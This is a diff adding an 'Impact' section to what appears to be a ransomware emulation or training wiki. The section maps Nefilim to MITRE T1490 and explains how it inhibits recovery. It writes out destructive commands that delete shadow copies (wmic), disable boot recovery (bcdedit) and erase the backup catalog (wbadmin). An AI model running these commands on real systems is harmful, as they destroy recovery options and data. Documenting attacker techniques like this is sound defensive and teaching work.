@@ -251,4 +251,20 @@ Install MEGASync to the machine. In this screenshot, any files moved to C:\Users
 
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/MEGASync.PNG)
 
+## 4.10. Impact
+**T1490: Inhibit System Recovery.** Nefilim executes several commands to delete volume shadow copies and backups. This is a common technique that ransomware employs to prevent recovery of encrypted files. 
 
+wmic to delete all volume shadow copies on the system to prevent recovery. 
+```
+wmic shadowcopy delete
+```
+bcdedit.exe to disable automatic Windows recovery features by modifying boot configuration data.
+```
+bcdedit /set {default} recoveryenabled No
+bcdedit /set {default} bootstatuspolicy ignoreallfailures
+```
+
+wbadmin to delete the backup catalog.
+```
+wbadmin delete catalog -quiet
+```
